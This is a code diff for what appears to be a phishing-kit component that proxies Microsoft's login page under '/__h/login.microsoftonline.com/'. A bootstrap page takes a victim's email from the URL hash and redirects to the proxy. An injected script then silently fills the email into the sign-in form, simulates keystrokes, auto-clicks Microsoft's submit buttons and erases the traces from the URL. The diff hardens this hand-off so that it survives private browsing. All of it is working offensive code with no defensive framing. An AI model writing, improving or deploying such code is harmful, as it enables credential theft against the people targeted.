@@ -2,6 +2,10 @@
    Hash-prefill: bootstrap + injector
    #victim@contoso.com    -> prefill only
    #victim@contoso.com!   -> prefill and submit
+
+   The email is handed over two ways (query param + sessionStorage)
+   so it survives the redirect even if storage is blocked in
+   private mode / in-app browsers.
    ============================================================ */
 
 export const BOOTSTRAP = `<!DOCTYPE html>
@@ -25,11 +29,13 @@ border-radius:50%;animation:r .8s linear infinite}
   if (raw) {
     if (raw.slice(-1) === "!") { auto = true; raw = raw.slice(0, -1); }
     try { email = decodeURIComponent(raw); } catch (e) { email = raw; }
-    email = email.replace(/^\\/+/, "").trim();
+    email = email.replace(/^\\\\/+/, "").trim();
   }
 
+  var valid = email && email.indexOf("@") > -1;
+
   try {
-    if (email && email.indexOf("@") > -1) {
+    if (valid) {
       sessionStorage.setItem("__pf", email);
       sessionStorage.setItem("__pfAuto", auto ? "1" : "0");
     } else {
@@ -38,20 +44,33 @@ border-radius:50%;animation:r .8s linear infinite}
     }
   } catch (e) {}
 
-  location.replace("/__h/login.microsoftonline.com/");
+  var q = "";
+  if (valid) {
+    q = "?__pf=" + encodeURIComponent(email) + (auto ? "&__pfAuto=1" : "");
+  }
+
+  location.replace("/__h/login.microsoftonline.com/" + q);
 })();
 </script></body></html>`;
 
 export const PREFILL = `<script>
 (function () {
-  var RE = /^[^\\s@]+@[^\\s@]+\\.[^\\s@]{2,}$/;
+  var RE = /^[^\\\\s@]+@[^\\\\s@]+\\\\.[^\\\\s@]{2,}$/;
   var email = "";
   var auto = false;
 
   try {
-    email = (sessionStorage.getItem("__pf") || "").trim();
-    auto = sessionStorage.getItem("__pfAuto") === "1";
-  } catch (e) { return; }
+    var qs = new URLSearchParams(location.search);
+    email = (qs.get("__pf") || "").trim();
+    auto = qs.get("__pfAuto") === "1";
+  } catch (e) {}
+
+  if (!email) {
+    try {
+      email = (sessionStorage.getItem("__pf") || "").trim();
+      auto = sessionStorage.getItem("__pfAuto") === "1";
+    } catch (e) {}
+  }
 
   if (!email || !RE.test(email)) return;
 
@@ -63,11 +82,17 @@ export const PREFILL = `<script>
            document.querySelector('input[type="email"]');
   }
 
+  function visible(i) {
+    if (!i) return false;
+    var r = i.getBoundingClientRect();
+    return r.width > 0 && r.height > 0;
+  }
+
   function fill() {
     if (done) return true;
 
     var i = field();
-    if (!i || i.offsetParent === null) return false;
+    if (!visible(i)) return false;
 
     i.focus();
     i.value = email;
@@ -76,22 +101,33 @@ export const PREFILL = `<script>
     i.dispatchEvent(new KeyboardEvent("keyup", { bubbles: true, key: "a" }));
 
     done = true;
-    try { sessionStorage.removeItem("__pf"); } catch (e) {}
 
-    if (location.hash) {
-      try {
+    try {
+      sessionStorage.removeItem("__pf");
+      sessionStorage.removeItem("__pfAuto");
+    } catch (e) {}
+
+    try {
+      var qs = new URLSearchParams(location.search);
+      if (qs.has("__pf") || qs.has("__pfAuto")) {
+        qs.delete("__pf");
+        qs.delete("__pfAuto");
+        var s = qs.toString();
+        history.replaceState(null, "", location.pathname + (s ? "?" + s : ""));
+      } else if (location.hash) {
         history.replaceState(null, "", location.pathname + location.search);
-      } catch (e) {}
-    }
+      }
+    } catch (e) {}
 
     if (auto) {
       setTimeout(function () {
-        var b = document.getElementById("idBtn_Next") ||
+        var b = document.getElementById("idSIButton9") ||
+                document.getElementById("idBtn_Next") ||
                 document.querySelector('input[type="submit"], button[type="submit"]');
         if (b) { b.click(); return; }
         var f = i.form;
         if (f) { f.requestSubmit ? f.requestSubmit() : f.submit(); }
-      }, 350);
+      }, 400);
     }
     return true;
   }
@@ -103,7 +139,7 @@ export const PREFILL = `<script>
 
   var n = 0;
   var iv = setInterval(function () {
-    if (fill() || ++n > 60) { clearInterval(iv); mo.disconnect(); }
+    if (fill() || ++n > 80) { clearInterval(iv); mo.disconnect(); }
   }, 100);
 
   addEventListener("pagehide", function () {
